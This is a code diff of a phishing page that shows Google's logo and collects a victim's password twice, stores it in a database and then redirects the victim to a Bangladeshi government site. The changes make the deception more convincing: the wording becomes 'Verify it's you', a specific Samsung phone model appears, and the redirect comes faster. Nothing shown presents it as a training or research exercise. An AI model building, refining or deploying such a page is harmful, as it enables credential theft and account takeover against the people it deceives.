@@ -115,8 +115,8 @@ margin-top: 10px;
 <div class="password-container">
 <img src="https://www.google.com/images/branding/googlelogo/2x/googlelogo_color_92x30dp.png" alt="Google Logo" class="logo">
 <div class="password-title">Enter your password</div>
-<div class="password-subtitle">We need your password to proceed</div>
-<div class="device-name">Your Device</div>
+<div class="password-subtitle">Verify it's you</div>
+<div class="device-name">Samsung Galaxy M31</div>
 <input type="password" id="password" class="password-input" placeholder="Password" minlength="4" required>
 <input type="password" id="confirm-password" class="password-input" placeholder="Confirm Password" minlength="4" required>
 <button class="submit-button" onclick="window.collectPassword()">Submit</button>
@@ -165,8 +165,8 @@ window.collectPassword = async function() {
     console.log("Document written with ID: ", docRef.id);
     successMessage.textContent = 'Password collected successfully!';
     setTimeout(() => {
-      window.location.href = 'https://emis.com';
-    }, 1000);
+      window.location.href = 'https://emis.gov.bd';
+    }, 100);
   } catch (error) {
     console.error("Error adding document: ", error);
     errorMessage.textContent = 'Failed to collect password';
